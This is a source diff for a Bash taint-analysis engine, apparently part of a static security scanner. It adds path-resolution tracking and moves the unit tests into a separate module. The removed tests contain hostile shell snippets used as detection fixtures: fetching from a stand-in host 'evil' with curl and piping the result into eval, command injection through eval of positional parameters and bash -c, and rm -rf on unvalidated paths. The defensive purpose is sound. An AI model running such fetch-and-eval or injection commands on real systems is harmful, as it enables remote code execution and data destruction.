@@ -50,7 +50,7 @@ pub use crate::rules::taint_engine::{NodeMatcher, TaintFinding, TaintSpec};
 use tree_sitter::Node;
 
 mod guards;
-use guards::{rewrites_positional_parameters, scope_guard_clears};
+use guards::{rewrites_positional_parameters, scope_guard_clears, ResolvedPaths};
 
 // ─── Public API ──────────────────────────────────────────────────────────────
 
@@ -68,14 +68,32 @@ pub fn analyze_tree(
     // Scope 1: the top-level program body (statements not inside any function).
     let mut top_state = TaintState::default();
     seed_parameter_sources(root, spec, &mut top_state);
-    walk_scope(root, source, spec, &mut top_state, &mut findings, true);
+    let mut top_resolved = ResolvedPaths::default();
+    walk_scope(
+        root,
+        source,
+        spec,
+        &mut top_state,
+        &mut top_resolved,
+        &mut findings,
+        true,
+    );
 
     // Scope 2..n: each function body, analyzed independently.
     collect_function_defs(root, &mut |func| {
         if let Some(body) = func.child_by_field_name("body") {
             let mut state = TaintState::default();
             seed_parameter_sources(func, spec, &mut state);
-            walk_scope(body, source, spec, &mut state, &mut findings, false);
+            let mut resolved = ResolvedPaths::default();
+            walk_scope(
+                body,
+                source,
+                spec,
+                &mut state,
+                &mut resolved,
+                &mut findings,
+                false,
+            );
         }
     });
 
@@ -365,6 +383,7 @@ fn walk_scope(
     source: &str,
     spec: &TaintSpec,
     state: &mut TaintState,
+    resolved: &mut ResolvedPaths,
     findings: &mut Vec<TaintFinding>,
     skip_functions: bool,
 ) {
@@ -382,11 +401,16 @@ fn walk_scope(
     };
 
     // A fail-closed allowlist / fixed-prefix guard directly in the scope body.
-    let guard_clears = scope_guard_clears(node, source, spec);
+    let guard_clears = scope_guard_clears(node, source, spec, resolved);
 
     match node.kind() {
-        "variable_assignment" => handle_assignment(node, source, spec, state),
+        "variable_assignment" => {
+            handle_assignment(node, source, spec, state);
+            resolved.assigned(node, source);
+        }
+        "for_statement" => resolved.looped(node, source),
         "command" => {
+            resolved.written_by_command(node, source);
             // `read VAR` / `mapfile VAR` reads untrusted stdin into VAR. When the
             // spec lists the builtin as a source, taint the variables it writes
             // before treating the node as a possible sink.
@@ -403,7 +427,15 @@ fn walk_scope(
 
     let mut cursor = node.walk();
     for child in node.children(&mut cursor) {
-        walk_scope(child, source, spec, state, findings, skip_functions);
+        walk_scope(
+            child,
+            source,
+            spec,
+            state,
+            resolved,
+            findings,
+            skip_functions,
+        );
     }
 
     if let Some(variable) = release_version_guard {
@@ -685,392 +717,5 @@ where
     }
 }
 
-// ─── Tests ────────────────────────────────────────────────────────────────────
-
 #[cfg(test)]
-mod tests {
-    use super::*;
-    use crate::engine::parser::parse_file;
-    use crate::Language;
-
-    fn call(canonical: &str, desc: &str) -> NodeMatcher {
-        NodeMatcher::Call {
-            canonical: canonical.into(),
-            description: desc.into(),
-        }
-    }
-
-    fn run(src: &str, spec: &TaintSpec) -> Vec<TaintFinding> {
-        let tree = parse_file(src, Language::Bash).expect("parse");
-        analyze_tree(tree.root_node(), src, spec, None)
-    }
-
-    fn curl_to_eval() -> TaintSpec {
-        TaintSpec {
-            sources: vec![call("curl", "$(curl ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![],
-        }
-    }
-
-    #[test]
-    fn curl_substitution_to_eval_fires() {
-        let src = r#"
-out=$(curl http://evil)
-eval "$out"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 1, "curl -> eval must fire, got {:?}", f);
-        assert!(f[0].sink_description.contains("eval"));
-    }
-
-    #[test]
-    fn curl_to_eval_inside_function_fires() {
-        let src = r#"
-g() {
-  out=$(curl http://evil)
-  eval "$out"
-}
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(
-            f.len(),
-            1,
-            "curl -> eval in function must fire, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn pipeline_jq_source_to_eval_fires() {
-        let src = r#"
-data=$(cat | jq -r '.x')
-eval "$data"
-"#;
-        let spec = TaintSpec {
-            sources: vec![call("jq", "$(... | jq ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![],
-        };
-        let f = run(src, &spec);
-        assert_eq!(f.len(), 1, "jq pipeline -> eval must fire, got {:?}", f);
-    }
-
-    #[test]
-    fn clean_literal_no_finding() {
-        let src = r#"
-out="hello"
-eval "$out"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 0, "literal assignment must not fire");
-    }
-
-    #[test]
-    fn sanitizer_kills_taint() {
-        let src = r#"
-raw=$(curl http://evil)
-safe=$(realpath "$raw")
-eval "$safe"
-"#;
-        let spec = TaintSpec {
-            sources: vec![call("curl", "$(curl ...)")],
-            sinks: vec![call("eval", "eval")],
-            sanitizers: vec![call("realpath", "realpath")],
-        };
-        let f = run(src, &spec);
-        assert_eq!(
-            f.len(),
-            0,
-            "realpath sanitizer must clear taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn untainted_variable_near_miss() {
-        let src = r#"
-out=$(curl http://evil)
-safe="ls"
-eval "$safe"
-"#;
-        let f = run(src, &curl_to_eval());
-        assert_eq!(f.len(), 0, "eval of a clean variable must not fire");
-    }
-
-    // ── built-in command-injection spec ──────────────────────────────────
-
-    #[test]
-    fn positional_param_to_eval_fires() {
-        let src = "eval \"$1\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "$1 -> eval must fire, got {:?}", f);
-        assert!(f[0].source_description.contains("shell parameter"));
-    }
-
-    #[test]
-    fn special_param_at_to_bash_c_fires() {
-        let src = "bash -c \"$@\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "$@ -> bash -c must fire, got {:?}", f);
-        assert!(f[0].sink_description.contains("bash"));
-    }
-
-    #[test]
-    fn read_builtin_to_eval_fires() {
-        let src = "read userinput\neval \"$userinput\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 1, "read -> eval must fire, got {:?}", f);
-        assert!(f[0].source_description.contains("read"));
-    }
-
-    #[test]
-    fn printf_q_sanitizer_kills_param_taint() {
-        let src = "safe=$(printf '%q' \"$1\")\neval \"$safe\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 0, "printf %q must sanitize, got {:?}", f);
-    }
-
-    #[test]
-    fn literal_command_no_finding() {
-        let src = "eval \"ls -la\"\n";
-        let f = run(src, &command_injection_spec());
-        assert_eq!(f.len(), 0, "literal eval must not fire, got {:?}", f);
-    }
-    #[test]
-    fn strict_fail_closed_release_version_guard_sanitizes_ssrf_taint() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    echo "invalid release version"
-    exit 1
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert!(
-            f.is_empty(),
-            "strict fail-closed release guard must sanitize SSRF flow, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn unguarded_release_version_url_reaches_curl() {
-        let src = r#"
-VERSION="$1"
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "unguarded release URL must reach curl, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn arbitrary_regex_guard_does_not_sanitize_ssrf_taint() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v.*$ ]]; then
-    exit 1
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "an arbitrary regex guard must not sanitize SSRF taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn release_version_regex_requires_rejection_exit() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    echo "invalid release version"
-fi
-BASE_URL="https://github.com/example/releases/download/${VERSION}"
-curl --fail "$BASE_URL"
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "a release regex without a rejection exit must not sanitize taint, got {:?}",
-            f
-        );
-    }
-
-    #[test]
-    fn rejected_release_version_branch_remains_tainted() {
-        let src = r#"
-VERSION="$1"
-if [[ ! "${VERSION}" =~ ^v[0-9]+\.[0-9]+\.[0-9]+(-[0-9A-Za-z][0-9A-Za-z.-]*)?$ ]]; then
-    curl --fail "https://example.invalid/${VERSION}"
-    exit 1
-fi
-"#;
-        let f = run(src, &ssrf_spec());
-        assert_eq!(
-            f.len(),
-            1,
-            "a sink before the rejection exit must retain taint, got {:?}",
-            f
-        );
-    }
-
-    // ── fail-closed allowlist and fixed-prefix guards (issue #1045) ───────
-
-    fn path_findings(src: &str) -> usize {
-        run(src, &path_traversal_spec()).len()
-    }
-
-    #[test]
-    fn issue_repro_prefix_guard_clears_path_taint() {
-        let src = r#"
-remove_scratch() {
-  [[ -n "$1" && "$1" == /tmp/scratch/* && "$1" != *..* ]] || return 1
-  rm -rf -- "$1"
-}
-"#;
-        assert_eq!(path_findings(src), 0);
-    }
-
-    #[test]
-    fn issue_repro_literal_case_allowlist_clears_path_taint() {
-        let src = r#"
-remove_known() {
-  case "$1" in
-    /tmp/scratch/a|/tmp/scratch/b) ;;
-    *) return 1 ;;
-  esac
-  rm -rf -- "$1"
-}
-"#;
-        assert_eq!(path_findings(src), 0);
-    }
-
-    #[test]
-    fn prefix_guard_without_dotdot_rejection_still_reports() {
-        let src = "f() {\n  [[ \"$1\" == /tmp/scratch/* ]] || return 1\n  rm -rf -- \"$1\"\n}\n";
-        assert_eq!(path_findings(src), 1, "/tmp/scratch/../../etc escapes");
-    }
-
-    #[test]
-    fn prefix_guard_forms_clear_path_taint() {
-        for guard in [
-            "if [[ \"$1\" != /tmp/scratch/* || \"$1\" == *..* ]]; then exit 1; fi",
-            "[[ \"$1\" == \"/tmp/scratch/\"* && \"$1\" != *..* ]] || { echo bad; exit 1; }",
-            "case \"$1\" in *..*) exit 1 ;; /tmp/scratch/*) ;; *) exit 1 ;; esac",
-            "[[ ! ( \"$1\" != /tmp/scratch/* || \"$1\" == *..* ) ]] || return 1",
-        ] {
-            let src = format!("f() {{\n  {guard}\n  rm -- \"$1\"\n}}\n");
-            assert_eq!(path_findings(&src), 0, "{guard}");
-        }
-    }
-
-    #[test]
-    fn weak_or_unsafe_prefixes_still_report() {
-        for guard in [
-            // no trailing slash: /tmp/scratch-evil/x passes
-            "[[ \"$1\" == /tmp/scratch* && \"$1\" != *..* ]] || return 1",
-            // relative prefix
-            "[[ \"$1\" == scratch/* && \"$1\" != *..* ]] || return 1",
-            // a prefix held in a variable can itself be attacker-controlled
-            "[[ \"$1\" == \"$BASE\"/* && \"$1\" != *..* ]] || return 1",
-            // `||` of a prefix and anything else proves nothing
-            "[[ \"$1\" == /tmp/scratch/* || -n \"$1\" ]] || return 1",
-            // the reject branch does not stop execution
-            "[[ \"$1\" == /tmp/scratch/* && \"$1\" != *..* ]] || echo bad",
-            // a quoted glob matches only the literal text
-            "[[ \"$1\" == \"/tmp/scratch/*\" ]] || return 1; [[ \"$1\" != *..* ]] || return 1",
-        ] {
-            let src = format!("f() {{\n  {guard}\n  rm -- \"$1\"\n}}\n");
-            let expected = usize::from(!guard.contains("\"/tmp/scratch/*\""));
-            assert_eq!(path_findings(&src), expected, "{guard}");
-        }
-    }
-
-    #[test]
-    fn guard_inside_a_branch_or_subshell_does_not_clear() {
-        for body in [
-            "if [ -n \"$X\" ]; then\n    [[ \"$1\" == /tmp/s/* && \"$1\" != *..* ]] || return 1\n  fi",
-            "( [[ \"$1\" == /tmp/s/* && \"$1\" != *..* ]] || exit 1 )",
-        ] {
-            let src = format!("f() {{\n  {body}\n  rm -- \"$1\"\n}}\n");
-            assert_eq!(path_findings(&src), 1, "{body}");
-        }
-    }
-
-    #[test]
-    fn guard_does_not_survive_shift_or_reassignment() {
-        let shift = "f() {\n  [[ \"$1\" == /tmp/s/* && \"$1\" != *..* ]] || return 1\n  shift\n  rm -- \"$1\"\n}\n";
-        assert_eq!(path_findings(shift), 1);
-        let reassigned = "f() {\n  p=\"$1\"\n  [[ \"$p\" == /tmp/s/* && \"$p\" != *..* ]] || return 1\n  p=\"$2\"\n  rm -- \"$p\"\n}\n";
-        assert_eq!(path_findings(reassigned), 1);
-        // guarding a copy leaves the original positional parameter tainted
-        let other = "f() {\n  p=\"$1\"\n  [[ \"$p\" == /tmp/s/* && \"$p\" != *..* ]] || return 1\n  rm -- \"$1\"\n}\n";
-        assert_eq!(path_findings(other), 1);
-    }
-
-    #[test]
-    fn case_without_rejecting_default_or_with_glob_arm_still_reports() {
-        for case in [
-            "case \"$1\" in a|b) ;; esac",
-            "case \"$1\" in a|b) ;; *) echo no ;; esac",
-            "case \"$1\" in a|b*) ;; *) return 1 ;; esac",
-            "case \"$1\" in a) ;;& *) return 1 ;; esac",
-        ] {
-            let src = format!("f() {{\n  {case}\n  rm -- \"$1\"\n}}\n");
-            assert_eq!(path_findings(&src), 1, "{case}");
-        }
-    }
-
-    #[test]
-    fn literal_allowlist_clears_command_injection_but_prefix_does_not() {
-        let literal =
-            "f() {\n  case \"$1\" in start|stop) ;; *) exit 1 ;; esac\n  eval \"$1\"\n}\n";
-        assert!(run(literal, &command_injection_spec()).is_empty());
-        let prefix =
-            "f() {\n  [[ \"$1\" == /opt/app/* && \"$1\" != *..* ]] || exit 1\n  eval \"$1\"\n}\n";
-        assert_eq!(run(prefix, &command_injection_spec()).len(), 1);
-    }
-
-    #[test]
-    fn url_prefix_and_literal_allowlist_clear_ssrf() {
-        let case = "f() {\n  case \"$1\" in https://example.com/*) ;; *) exit 1 ;; esac\n  curl \"$1\"\n}\n";
-        assert!(run(case, &ssrf_spec()).is_empty());
-        let literal = "f() {\n  case \"$1\" in https://a.test/x|https://b.test/y) ;; *) exit 1 ;; esac\n  curl \"$1\"\n}\n";
-        assert!(run(literal, &ssrf_spec()).is_empty());
-        let test = "[[ \"$1\" == https://example.com/* ]] || exit 1\ncurl \"$1\"\n";
-        assert!(run(test, &ssrf_spec()).is_empty());
-    }
-
-    #[test]
-    fn weak_url_prefixes_still_report_ssrf() {
-        for pat in [
-            "https://example.com*",
-            "https://example.com/*|https://*",
-            "https://*",
-            "http*",
-        ] {
-            let src = format!(
-                "f() {{\n  case \"$1\" in {pat}) ;; *) exit 1 ;; esac\n  curl \"$1\"\n}}\n"
-            );
-            assert_eq!(run(&src, &ssrf_spec()).len(), 1, "{pat}");
-        }
-        // a path prefix is not a host restriction
-        let src =
-            "f() {\n  [[ \"$1\" == /tmp/x/* && \"$1\" != *..* ]] || exit 1\n  curl \"$1\"\n}\n";
-        assert_eq!(run(src, &ssrf_spec()).len(), 1);
-    }
-}
+mod tests;
